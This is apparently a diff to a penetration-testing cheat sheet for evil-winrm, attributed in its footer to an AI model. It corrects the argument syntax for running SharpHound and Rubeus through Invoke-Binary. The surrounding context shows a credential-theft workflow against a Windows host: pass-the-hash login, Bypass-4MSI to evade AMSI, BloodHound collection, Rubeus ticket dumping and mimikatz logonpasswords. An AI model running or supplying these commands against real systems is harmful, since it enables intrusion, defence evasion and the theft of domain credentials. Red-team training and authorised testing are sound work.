@@ -92,8 +92,9 @@ evil-winrm -i 192.168.1.10 -u Administrator -p Password -e /opt/assemblies/
 
 ```powershell
 # In session — Invoke-Binary to run .NET assembly
-Invoke-Binary SharpHound.exe -c All
-Invoke-Binary Rubeus.exe dump /nowrap
+# Several arguments go in ONE quoted, comma-separated string; anything after a space is dropped
+Invoke-Binary SharpHound.exe '-c, All'
+Invoke-Binary Rubeus.exe 'dump, /nowrap'
 Invoke-Binary Seatbelt.exe -group=all
 Invoke-Binary SharpDPAPI.exe triage
 ```
@@ -128,11 +129,11 @@ evil-winrm -i 192.168.1.10 -u Administrator -H NTLMhash -e /opt/assemblies/ -s /
 Bypass-4MSI
 
 # 3. Run BloodHound collection
-Invoke-Binary SharpHound.exe -c All
+Invoke-Binary SharpHound.exe '-c, All'
 download 20240101120000_BloodHound.zip
 
 # 4. Dump credentials
-Invoke-Binary Rubeus.exe dump /nowrap
+Invoke-Binary Rubeus.exe 'dump, /nowrap'
 # Or:
 upload /opt/tools/mimikatz.exe
 .\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
@@ -170,5 +171,5 @@ Test-WSMan -ComputerName 192.168.1.10
 ---
 
 *Created: 2026-03-06*
-*Updated: 2026-07-31*
+*Updated: 2026-12-22*
 *Model: claude-opus-5*
